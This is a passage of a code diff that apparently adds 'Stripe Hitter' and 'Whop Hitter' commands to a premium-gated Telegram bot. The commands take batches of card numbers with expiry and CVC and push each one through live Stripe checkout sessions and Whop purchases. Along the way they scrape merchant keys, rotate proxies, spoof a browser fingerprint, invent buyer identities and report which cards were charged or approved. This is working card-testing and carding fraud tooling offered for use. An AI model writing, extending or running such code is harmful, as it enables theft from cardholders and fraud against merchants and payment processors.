+                pk = mm.group(1)
+                break
+        for p in [r'"amount":\s*(\d+)', r'"total":\s*(\d+)', r'amount:\s*(\d+)']:
+            mm = re.search(p, content)
+            if mm and mm.group(1).isdigit():
+                amt = mm.group(1)
+                break
+    except Exception:
+        pass
+    return pk, cs, amt
+
+async def stripe_request_1(session, pk, cs, cc, proxy_url=None):
+    s = _stripe_fresh_session()
+    h = _stripe_headers()
+    em = f"user{int(time.time())}{secrets.token_hex(3)}@example.com"
+    nm = f"Test Customer {secrets.token_hex(4)}"
+    dp = [
+        "type=card",
+        f'card%5Bnumber%5D={cc["number"]}',
+        f'card%5Bcvc%5D={cc["cvc"]}',
+        f'card%5Bexp_month%5D={cc["exp_month"]}',
+        f'card%5Bexp_year%5D={cc["exp_year"][-2:]}',
+        f"billing_details%5Bname%5D={_url_quote(nm)}",
+        f"billing_details%5Bemail%5D={_url_quote(em)}",
+        "billing_details%5Baddress%5D%5Bcountry%5D=US",
+        f'guid={s["guid"]}', f'muid={s["muid"]}', f'sid={s["sid"]}', f"key={pk}",
+        f'client_attribution_metadata%5Bclient_session_id%5D={s["client_session_id"]}',
+        f"client_attribution_metadata%5Bcheckout_session_id%5D={cs}",
+        f'client_attribution_metadata%5Bcheckout_config_id%5D={s["checkout_config_id"]}',
+    ]
+    try:
+        async with session.post("https://api.stripe.com/v1/payment_methods", headers=h, data="&".join(dp), proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=25)) as r:
+            rj = await r.json(content_type=None)
+        if isinstance(rj, dict) and str(rj.get("id", "")).startswith("pm_"):
+            return True, rj, ""
+        err = (rj.get("error") or {}).get("message", "No pm") if isinstance(rj, dict) else "Bad"
+        return False, rj if isinstance(rj, dict) else {}, err
+    except Exception as e:
+        return False, {"error": {"message": str(e)}}, str(e)
+
+async def stripe_request_2(session, pk, cs, pm_id, amount, proxy_url=None):
+    s = _stripe_fresh_session()
+    h = _stripe_headers()
+    dp = [
+        "eid=NA", f"payment_method={pm_id}", f"expected_amount={amount}",
+        "expected_payment_method_type=card",
+        f'guid={s["guid"]}', f'muid={s["muid"]}', f'sid={s["sid"]}', f"key={pk}",
+        f'client_attribution_metadata%5Bclient_session_id%5D={s["client_session_id"]}',
+        f"client_attribution_metadata%5Bcheckout_session_id%5D={cs}",
+        f'client_attribution_metadata%5Bcheckout_config_id%5D={s["checkout_config_id"]}',
+    ]
+    try:
+        async with session.post(f"https://api.stripe.com/v1/payment_pages/{cs}/confirm", headers=h, data="&".join(dp), proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=25)) as r:
+            rj = await r.json(content_type=None)
+        if not isinstance(rj, dict):
+            return False, {}, "Bad"
+        st = rj.get("status")
+        if st in ("succeeded", "requires_action", "processing", "requires_capture"):
+            return True, rj, st
+        if "error" in rj:
+            return False, rj, rj["error"].get("message", "Error")
+        return False, rj, f"Unknown: {st}"
+    except Exception as e:
+        return False, {"error": {"message": str(e)}}, str(e)
+
+async def stripe_check_card(session, card, pk, cs, amount, proxy_url=None):
+    p = card.split("|")
+    if len(p) < 4:
+        return {"status": "Declined", "message": "Invalid card", "card": card}
+    cc = {
+        "number": p[0],
+        "exp_month": p[1].zfill(2),
+        "exp_year": "20" + p[2] if len(p[2]) == 2 else p[2],
+        "cvc": p[3],
+    }
+    ok1, r1, m1 = await stripe_request_1(session, pk, cs, cc, proxy_url)
+    if not ok1:
+        return {"status": "Declined", "message": f"PM: {m1}", "card": card}
+    pm = r1.get("id")
+    ok2, r2, m2 = await stripe_request_2(session, pk, cs, pm, amount, proxy_url)
+    if ok2:
+        st = r2.get("status", "")
+        if st == "succeeded":
+            return {"status": "Charged", "message": "Charged", "card": card, "amount": amount}
+        if st == "requires_action":
+            return {"status": "Approved", "message": "3DS required", "card": card, "amount": amount}
+        if st == "processing":
+            return {"status": "Charged", "message": "Processing", "card": card, "amount": amount}
+        return {"status": "Approved", "message": st, "card": card, "amount": amount}
+    return {"status": "Declined", "message": m2, "card": card}
+
+@bot.on(events.NewMessage(pattern=r'^/st(?:@\w+)?(?:\s|$)'))
+async def stripe_hitter_cmd(event):
+    user_id = event.sender_id
+    save_user(user_id)
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    if not (is_admin(user_id) or is_premium(user_id)):
+        await event.reply(premium_emoji("❌ <b>/st Stripe Hitter sirf Premium / Admin / Owner ke liye hai.</b>"), parse_mode="html")
+        return
+    parts = (event.message.text or "").split()
+    url = parts[1].strip() if (len(parts) >= 2 and parts[1].startswith("http")) else None
+    raw_cc = " ".join(parts[2:] if url else parts[1:])
+    if not url:
+        await event.reply(premium_emoji("⚠️ <b>Usage:</b> <code>/st https://checkout.stripe.com/... 4111111111111111|12|2028|123</code>"), parse_mode="html")
+        return
+    cards = extract_cc(raw_cc)[: (50 if is_admin(user_id) else 15)]
+    if not cards:
+        await event.reply(premium_emoji("❌ <b>Koi valid card nahi mila.</b>"), parse_mode="html")
+        return
+    px_url = _hitter_proxy_url()
+    status_msg = await event.reply(premium_emoji(f"⚡ <b>STRIPE HITTER</b> — Checking <code>{len(cards)}</code> card(s)..."), parse_mode="html")
+    async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=40)) as session:
+        pk, cs, amount = await stripe_extract_from_api(session, url, px_url)
+        if not (pk and cs):
+            pk2, cs2, amt2 = await stripe_manual_extract(session, url, px_url)
+            pk, cs, amount = pk or pk2, cs or cs2, amount or amt2
+        if not (pk and cs):
+            await status_msg.edit(premium_emoji("❌ <b>Stripe checkout session (pk/cs) extract nahi ho saka.</b>"), parse_mode="html")
+            return
+        amount = amount or "100"
+        amount_usd = int(amount) / 100 if str(amount).isdigit() else 0.0
+        cg = ap = dc = 0
+        out_lines = []
+        for card in cards:
+            res = await stripe_check_card(session, card, pk, cs, amount, _hitter_proxy_url() or px_url)
+            update_daily_usage(user_id, 1)
+            st_val, msg_val = res.get("status", "Declined"), res.get("message", "Declined")
+            if st_val == "Charged":
+                cg += 1
+                out_lines.append(f"💎 <b>CHARGED</b> (<code>${amount_usd:.2f}</code>): <code>{card}</code> — <code>{msg_val}</code>")
+            elif st_val == "Approved":
+                ap += 1
+                out_lines.append(f"✅ <b>APPROVED</b> (<code>${amount_usd:.2f}</code>): <code>{card}</code> — <code>{msg_val}</code>")
+            else:
+                dc += 1
+                out_lines.append(f"❌ <b>DECLINED</b>: <code>{card}</code> — <code>{msg_val}</code>")
+        await status_msg.edit(
+            premium_emoji(
+                f"💳 <b>STRIPE HITTER DONE</b>\n"
+                f"💰 <b>Amount:</b> <code>${amount_usd:.2f}</code> | 💎 <code>{cg}</code> | ✅ <code>{ap}</code> | ❌ <code>{dc}</code>\n"
+                + "\n".join(out_lines[:20])
+            ),
+            parse_mode="html",
+        )
+
+def _whop_extract(html_text, url=""):
+    plan_id = account_id = None
+    if url:
+        for part in _urlparse(url).path.strip("/").split("/"):
+            if part.startswith("plan_"):
+                plan_id = part
+                break
+    if not plan_id:
+        pm = re.search(r'"(plan_[a-zA-Z0-9]+)"', html_text)
+        if pm:
+            plan_id = pm.group(1)
+    am = re.search(r'"(biz_[a-zA-Z0-9]+)"', html_text)
+    if am:
+        account_id = am.group(1)
+    return plan_id, account_id
+
+async def process_whop_checkout(url, cc, proxy_url=None):
+    if _curl_requests is None:
+        return {"success": False, "message": "curl_cffi not installed", "amount": 0, "currency": "USD"}
+    session = _curl_requests.Session(impersonate="chrome120")
+    proxies = {"http": proxy_url, "https": proxy_url} if proxy_url else None
+    aff = _parse_qs(_urlparse(url).query).get("a", [""])[0]
+    amount, currency = 0.0, "USD"
+    try:
+        r1 = await asyncio.to_thread(lambda: session.get(url, headers={"accept": "text/html,*/*", "user-agent": WHOP_UA}, proxies=proxies, verify=False, timeout=15))
+        html_text = r1.text if r1 else ""
+        plan_id, account_id = _whop_extract(html_text, url)
+        if not plan_id:
+            return {"success": False, "message": "Plan ID not found", "amount": 0, "currency": "USD"}
+        pk_m = re.search(r"pk_(?:live|test)_[a-zA-Z0-9]{20,}", html_text.replace("\\", ""))
+        stripe_key = pk_m.group(0) if pk_m else ""
+        if not stripe_key:
+            return {"success": False, "message": "Stripe key not found", "amount": 0, "currency": "USD"}
+        tok_payload = {
+            "card[number]": cc["number"], "card[exp_month]": cc["month"], "card[exp_year]": cc["year"],
+            "card[cvc]": cc["cvv"], "card[name]": cc["name"], "card[address_line1]": cc["line1"],
+            "card[address_city]": cc["city"], "card[address_state]": cc["state"], "card[address_zip]": cc["postal"],
+            "card[address_country]": "US",
+        }
+        rs = await asyncio.to_thread(lambda: session.post("https://api.stripe.com/v1/tokens", data=tok_payload, headers={"Authorization": f"Bearer {stripe_key}", "Content-Type": "application/x-www-form-urlencoded", "Origin": "https://whop.com"}, proxies=proxies, verify=False, timeout=15))
+        stok = rs.json().get("id") if rs and rs.status_code < 400 else None
+        if not stok:
+            return {"success": False, "message": "Stripe token failed", "amount": 0, "currency": "USD"}
+        hh = {"accept": "application/json", "content-type": "application/json", "user-agent": WHOP_UA, "x-trace-id": secrets.token_hex(16), "referer": url, "origin": "https://whop.com"}
+        p2 = {"items": [{"plan": plan_id, "quantity": 1}], "buyer": {"email": cc["email"], "name": cc["name"]}, "billing_details": {"email": cc["email"], "name": cc["name"]}}
+        if aff:
+            p2["affiliate_code"] = aff
+        r2 = await asyncio.to_thread(lambda: session.post("https://whop.com/api/v1/checkout_sessions", json=p2, headers=hh, proxies=proxies, verify=False, timeout=15))
+        if not r2 or r2.status_code >= 400:
+            return {"success": False, "message": "Checkout session failed", "amount": 0, "currency": "USD"}
+        d2 = r2.json()
+        chs, csec = d2.get("id", ""), d2.get("client_secret", "")
+        acc = d2.get("seller", {}).get("id") or account_id or ""
+        q = d2.get("quote", {})
+        amount = float(q.get("base_amount", 0) or 0)
+        currency = str(q.get("base_currency", "USD")).upper()
+        if not chs or not csec:
+            return {"success": False, "message": "No checkout ID", "amount": amount, "currency": currency}
+        session.cookies.set(f"whop_checkout_key_{chs}", csec, domain="whop.com")
+        addr = {"country": "US", "line1": cc["line1"], "city": cc["city"], "state": cc["state"], "postal_code": cc["postal"]}
+        hh["x-trace-id"] = secrets.token_hex(16)
+        rt = await asyncio.to_thread(lambda: session.post("https://whop.com/api/v1/confirmation_tokens", json={"account_id": acc, "type": "card", "payment_method": {"type": "card", "category": "card", "email": cc["email"], "card": {"token": stok}, "billing_details": {"email": cc["email"], "name": cc["name"], "address": addr}}, "billing_details": {"email": cc["email"], "name": cc["name"], "address": addr}, "checkout_session_id": chs}, headers=hh, proxies=proxies, verify=False, timeout=15))
+        ctok = (rt.json().get("id") or rt.json().get("confirmation_token")) if rt and rt.status_code < 400 else None
+        if not ctok:
+            return {"success": False, "message": "Confirmation token failed", "amount": amount, "currency": currency}
+        hh["x-trace-id"] = secrets.token_hex(16)
+        rp = await asyncio.to_thread(lambda: session.post(f"https://whop.com/api/v1/checkout_sessions/{chs}/confirm", json={"confirmation_token": ctok, "account_id": acc, "billing_details": {"email": cc["email"], "name": cc["name"], "address": addr}}, headers=hh, proxies=proxies, verify=False, timeout=15))
+        pr = rp.json() if rp else {}
+        st = pr.get("status") or pr.get("payment_status", "")
+        msg = (pr.get("error") or {}).get("message") or pr.get("message") or pr.get("decline_reason") or "Declined"
+        if rp and rp.status_code < 400 and st in ("succeeded", "paid", "complete"):
+            return {"success": True, "message": "Payment successful", "amount": amount, "currency": currency}
+        return {"success": False, "message": msg, "amount": amount, "currency": currency}
+    except Exception as e:
+        return {"success": False, "message": str(e)[:100], "amount": amount, "currency": currency}
+
+@bot.on(events.NewMessage(pattern=r'^/hit(?:@\w+)?(?:\s|$)'))
+async def whop_hitter_cmd(event):
+    user_id = event.sender_id
+    save_user(user_id)
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    if not (is_admin(user_id) or is_premium(user_id)):
+        await event.reply(premium_emoji("❌ <b>/hit Whop Hitter sirf Premium / Admin / Owner ke liye hai.</b>"), parse_mode="html")
+        return
+    parts = (event.message.text or "").split()[1:]
+    url = parts[0] if (parts and parts[0].startswith("http")) else ""
+    raw_text = " ".join(parts[1:] if url else parts)
+    if not url:
+        await event.reply(premium_emoji("⚠️ <b>Usage:</b> <code>/hit https://whop.com/checkout/... 4111111111111111|12|2028|123</code>"), parse_mode="html")
+        return
+    cards = extract_cc(raw_text)[: (50 if is_admin(user_id) else 15)]
+    if not cards:
+        await event.reply(premium_emoji("❌ <b>Koi valid card nahi mila.</b>"), parse_mode="html")
+        return
+    status_msg = await event.reply(premium_emoji(f"⚡ <b>WHOP HITTER</b> — Checking <code>{len(cards)}</code> card(s)..."), parse_mode="html")
+    paid = 0
+    lines = []
+    for card in cards:
+        n, mm, yy, cvv = card.split("|")
+        st = random.choice(list(_STATE_ZIPS.keys()))
+        cc_obj = {
+            "number": n, "month": mm, "year": yy, "cvv": cvv,
+            "email": f"buyer{random.randint(100,99999)}@gmail.com",
+            "name": f"{random.choice(_RZP_FNAMES)} {random.choice(_RZP_LNAMES)}",
+            "line1": f"{random.randint(100,9999)} {random.choice(_RZP_STREETS)}",
+            "city": _STATE_CITY[st], "state": st, "postal": _STATE_ZIPS[st],
+        }
+        res = await process_whop_checkout(url, cc_obj, _hitter_proxy_url())
+        update_daily_usage(user_id, 1)
+        if res.get("success"):
+            paid += 1
+            lines.append(f"💎 <b>WHOP PAID</b> (<code>{res.get('amount', 0):.2f} {res.get('currency', 'USD')}</code>): <code>{card}</code>")
+        else:
+            lines.append(f"❌ <b>FAILED</b>: <code>{card}</code> — <code>{res.get('message', 'Declined')}</code>")
+    await status_msg.edit(
+        premium_emoji(f"⚡ <b>WHOP HITTER DONE</b> — 💎 Paid: <code>{paid}</code> | ❌ Failed: <code>{len(cards)-paid}</code>\n" + "\n".join(lines[:20])),
+        parse_mode="html",
+    )
+
 # ============================================================
 # MAIN ENTRYPOINT
 # ============================================================
@@ -4970,3 +5814,4 @@ if __name__ == "__main__":
                 time.sleep(5)
             else:
                 time.sleep(10)
+Processed and analysed in code
